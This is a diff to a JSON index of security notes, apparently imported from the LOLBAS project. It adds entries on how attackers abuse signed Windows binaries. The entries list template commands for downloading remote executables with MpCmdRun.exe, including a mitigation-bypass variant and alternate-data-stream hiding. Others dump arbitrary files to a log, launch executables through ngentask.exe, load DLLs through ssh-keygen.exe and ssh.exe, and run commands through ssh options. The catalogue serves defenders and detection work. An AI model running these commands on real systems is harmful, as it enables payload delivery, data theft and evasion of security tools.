@@ -139933,6 +139933,7 @@
     "netsh-exe",
     "netsupport-rat",
     "ngen-exe",
+    "ngentask-exe",
     "nmcap-exe",
     "ntdsutil-exe",
     "ntsd-exe",
@@ -139997,6 +139998,7 @@
     "sqltoolsps-exe",
     "squirrel-exe",
     "ssh-exe",
+    "ssh-keygen-exe",
     "stordiag-exe",
     "syncappvpublishingserver-exe",
     "syncappvpublishingserver-vbs",
@@ -142622,6 +142624,7 @@
     "lolbas",
     "lolbin",
     "ads",
+    "copy",
     "download"
    ],
    "aliases": [],
@@ -142632,7 +142635,7 @@
    "links": [
     "lolbins"
    ],
-   "body": "# MpCmdRun.exe\n\nBinary part of Windows Defender. Used to manage settings in Windows Defender\n\n## How attackers use it\n- **Download** (T1105): Download file to specified path - Slashes work as well as dashes (/DownloadFile, /url, /path)\n  `MpCmdRun.exe -DownloadFile -url {REMOTEURL:.exe} -path {PATH_ABSOLUTE:.exe}`\n- **Download** (T1105): Download file to specified path. Slashes work as well as dashes (/DownloadFile, /url, /path). Updated version to bypass Windows 10 mitigation.\n  `copy \"C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18.2008.9-0\\MpCmdRun.exe\" C:\\Users\\Public\\Downloads\\MP.exe && chdir \"C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18.2008.9-0\\\" && \"C:\\Users\\Public\\Downloads\\MP.exe\" -DownloadFile -url {REMOTEURL:.exe} -path C:\\Users\\Public\\Downloads\\evil.exe`\n- **ADS** (T1564.004): Download file to machine and store it in Alternate Data Stream\n  `MpCmdRun.exe -DownloadFile -url {REMOTEURL:.exe} -path {PATH_ABSOLUTE:.exe}:evil.exe`\n\n## Normal locations\n- `C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18.2008.4-0\\MpCmdRun.exe`\n- `C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18.2008.7-0\\MpCmdRun.exe`\n- `C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18.2008.9-0\\MpCmdRun.exe`\n- `C:\\Program Files\\Windows Defender\\MpCmdRun.exe`\n- `C:\\Program Files (x86)\\Windows Defender\\MpCmdRun.exe`\n- `C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18.23110.3-0\\X86\\MpCmdRun.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
+   "body": "# MpCmdRun.exe\n\nBinary part of Windows Defender. Used to manage settings in Windows Defender\n\n## How attackers use it\n- **Download** (T1105): Download file to specified path - Slashes work as well as dashes (/DownloadFile, /url, /path)\n  `MpCmdRun.exe -DownloadFile -url {REMOTEURL:.exe} -path {PATH_ABSOLUTE:.exe}`\n- **Download** (T1105): Download file to specified path. Slashes work as well as dashes (/DownloadFile, /url, /path). Updated version to bypass Windows 10 mitigation.\n  `copy \"C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18.2008.9-0\\MpCmdRun.exe\" C:\\Users\\Public\\Downloads\\MP.exe && chdir \"C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18.2008.9-0\\\" && \"C:\\Users\\Public\\Downloads\\MP.exe\" -DownloadFile -url {REMOTEURL:.exe} -path C:\\Users\\Public\\Downloads\\evil.exe`\n- **ADS** (T1564.004): Download file to machine and store it in Alternate Data Stream\n  `MpCmdRun.exe -DownloadFile -url {REMOTEURL:.exe} -path {PATH_ABSOLUTE:.exe}:evil.exe`\n- **Copy** (T1552.001): Reads any user-accessible file and dumps its full contents to `%TEMP%\\MpCmdRun.log` (UTF-16LE). The file is passed to an internal XML parser which fails for non-XML input, but the raw file content is written to the log before the error.\n  `MpCmdRun.exe -DeviceControl -TestPolicyXml {PATH_ABSOLUTE} -Rules`\n\n## Normal locations\n- `C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18.2008.4-0\\MpCmdRun.exe`\n- `C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18.2008.7-0\\MpCmdRun.exe`\n- `C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18.2008.9-0\\MpCmdRun.exe`\n- `C:\\Program Files\\Windows Defender\\MpCmdRun.exe`\n- `C:\\Program Files (x86)\\Windows Defender\\MpCmdRun.exe`\n- `C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18.23110.3-0\\X86\\MpCmdRun.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
    "backlinks": []
   },
   {
@@ -143044,6 +143047,26 @@
     "lolbins"
    ],
    "body": "# Ngen.exe\n\nMicrosoft Native Image Generator.\n\n## How attackers use it\n- **Download** (T1105): Downloads payload from remote server using the Microsoft Native Image Generator utility.\n  `ngen.exe {REMOTEURL}`\n\n## Normal locations\n- `C:\\Windows\\Microsoft.NET\\Framework\\v2.0.50727\\ngen.exe`\n- `C:\\Windows\\Microsoft.NET\\Framework64\\v2.0.50727\\ngen.exe`\n- `C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\ngen.exe`\n- `C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\ngen.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
+   "backlinks": []
+  },
+  {
+   "id": "ngentask-exe",
+   "title": "Ngentask.exe (LOLBin)",
+   "type": "tool",
+   "tags": [
+    "lolbas",
+    "lolbin",
+    "execute"
+   ],
+   "aliases": [],
+   "severity": null,
+   "status": "imported",
+   "source": null,
+   "path": "notes/tools/lolbas/ngentask-exe.md",
+   "links": [
+    "lolbins"
+   ],
+   "body": "# Ngentask.exe\n\nMicrosoft .NET Framework Native Image Generator task host (Microsoft .NET Framework optimization service)\n\n## How attackers use it\n- **Execute** (T1218): The undocumented `/NGen:` argument overrides the default `<framework directory>\\ngen.exe` path and launches the supplied executable path as a child process with the fixed arguments `ExecuteQueuedItems 2 /LegacyServiceBehavior` (optionally `/Silent`). `/Critical` is only accepted with `/RuntimeWide`, and `/CriticalTaskTimeLimit:0` makes the task exit shortly after the child completes. The `/NGen:` value is taken literally and should not contain spaces.\n  `ngentask.exe /RuntimeWide /Critical /CriticalTaskTimeLimit:0 /NGen:{PATH_ABSOLUTE:.exe}`\n\n## Normal locations\n- `C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\ngentask.exe`\n- `C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\ngentask.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
    "backlinks": []
   },
   {
@@ -144338,6 +144361,26 @@
     "lolbins"
    ],
    "body": "# ssh.exe\n\nSsh.exe is the OpenSSH compatible client can be used to connect to Windows 10 (build 1809 and later) and Windows Server 2019 devices.\n\n## How attackers use it\n- **Execute** (T1202): Executes specified command on host machine. The prompt for password can be eliminated by adding the host's public key in the user's authorized_keys file. Adversaries can do the same for execution on remote machines.\n  `ssh localhost \"{CMD}\"`\n- **Execute** (T1202): Executes specified command from ssh.exe\n  `ssh -o ProxyCommand=\"{CMD}\" .`\n- **Execute** (T1202): Executes a DLL from an SMB share by abusing the PKCS11Provider option. The payload executes upon DLL load (DllMain) and requires exporting C_GetFunctionList to prevent premature termination by `ssh.exe`. Note that all backslashes should be escaped (i.e. every `\\` should be turned into `\\\\`).\n  `ssh -o PKCS11Provider=\"\\\\\\\\127.0.0.1\\\\Temp\\\\example.dll\" win@github.com`\n- **Execute** (T1202): Executes a local command via the `LocalCommand` option (enabled by `PermitLocalCommand=yes`) after the SSH session is successfully established and authenticated.\n  `ssh.exe -o \"StrictHostKeyChecking=no\" -o \"PermitLocalCommand=yes\" -o \"LocalCommand={CMD}\" user@host`\n- **Execute** (T1202): Executes a local command through the `KnownHostsCommand` option, which OpenSSH invokes to retrieve host keys during key exchange prior to user authentication. Does not require `PermitLocalCommand` and executes before authentication completes.\n  `ssh.exe -o \"StrictHostKeyChecking=no\" -o \"KnownHostsCommand=C:\\Windows\\System32\\cmd.exe /c {CMD}\" win@github.com`\n\n## Normal locations\n- `c:\\windows\\system32\\OpenSSH\\ssh.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
+   "backlinks": []
+  },
+  {
+   "id": "ssh-keygen-exe",
+   "title": "ssh-keygen.exe (LOLBin)",
+   "type": "tool",
+   "tags": [
+    "lolbas",
+    "lolbin",
+    "execute"
+   ],
+   "aliases": [],
+   "severity": null,
+   "status": "imported",
+   "source": null,
+   "path": "notes/tools/lolbas/ssh-keygen-exe.md",
+   "links": [
+    "lolbins"
+   ],
+   "body": "# ssh-keygen.exe\n\nKey-generation utility of OpenSSH for Windows.\n\n## How attackers use it\n- **Execute** (T1218): Loads the DLL at the given path into the `ssh-keygen` process via the PKCS#11 provider argument. `DllMain` executes immediately on load; `ssh-keygen` then fails to resolve `C_GetFunctionList` and exits with code 255.\n  `ssh-keygen -D \"{PATH:.dll}\"`\n\n## Normal locations\n- `C:\\Windows\\System32\\OpenSSH\\ssh-keygen.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
    "backlinks": []
   },
   {
